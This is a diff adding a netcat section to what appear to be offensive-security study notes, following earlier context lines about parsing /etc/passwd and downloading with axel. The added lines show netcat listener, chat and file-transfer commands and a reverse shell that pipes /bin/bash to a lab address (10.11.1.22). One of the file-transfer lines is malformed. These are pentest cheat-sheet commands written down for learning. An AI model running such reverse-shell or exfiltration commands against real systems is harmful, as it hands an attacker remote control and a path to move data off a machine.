@@ -42,5 +42,18 @@ Using /etc/passwd, extract the user and home directory fields for all users for 
 
 `axel -a -n 20 -o localFilename https://www.offensive-security.com/reports...`
 
+### Netcat
+`nc -nlvp 4444`  Set up a listener on one side
 
+`nc -nv 10.11.1.22 4444`  Connect to the listener on the other side "This is a chat"
 
+**transferring files**:
+
+`nc -nvlp 4444 > incoming.exe`           Set up listener and redirect to a file
+
+`nc -nlvp 10.11.1.22 4444 < filename`    Connect to listener and send the file
+
+### Setting up a reverse shell using netcat
+`nc -nvlp 4444`      Setup a listener
+
+`nc -nv 10.11.1.22 4444 -e /bin/bash `   Send a shell to the listener
